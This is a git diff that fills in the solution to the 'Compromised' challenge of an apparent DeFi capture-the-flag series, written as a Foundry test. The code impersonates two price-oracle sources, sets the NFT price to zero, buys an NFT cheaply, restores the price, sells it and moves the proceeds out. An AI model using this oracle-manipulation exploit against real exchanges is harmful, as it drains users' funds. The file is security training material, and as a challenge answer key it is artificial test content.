@@ -20,7 +20,6 @@ contract CompromisedChallenge is Test {
     uint256 constant PLAYER_INITIAL_ETH_BALANCE = 0.1 ether;
     uint256 constant TRUSTED_SOURCE_INITIAL_ETH_BALANCE = 2 ether;
 
-
     address[] sources = [
         0x188Ea627E3531Db590e6f1D71ED83628d1933088,
         0xA417D473c40a4d42BAd35f147c21eEa7973539D8,
@@ -75,7 +74,26 @@ contract CompromisedChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_compromised() public checkSolved {
-        
+        address o1 = 0x188Ea627E3531Db590e6f1D71ED83628d1933088;
+        address o2 = 0xA417D473c40a4d42BAd35f147c21eEa7973539D8;
+        vm.prank(o1, o1);
+        oracle.postPrice("DVNFT", 0);
+        vm.prank(o2, o2);
+        oracle.postPrice("DVNFT", 0);
+
+        vm.startPrank(player, player);
+        uint256 id = exchange.buyOne{value: 1}();
+        nft.approve(address(exchange), id);
+        vm.stopPrank();
+
+        vm.prank(o1, o1);
+        oracle.postPrice("DVNFT", INITIAL_NFT_PRICE);
+        vm.prank(o2, o2);
+        oracle.postPrice("DVNFT", INITIAL_NFT_PRICE);
+
+        vm.startPrank(player, player);
+        exchange.sellOne(id);
+        payable(recovery).transfer(INITIAL_NFT_PRICE);
     }
 
     /**
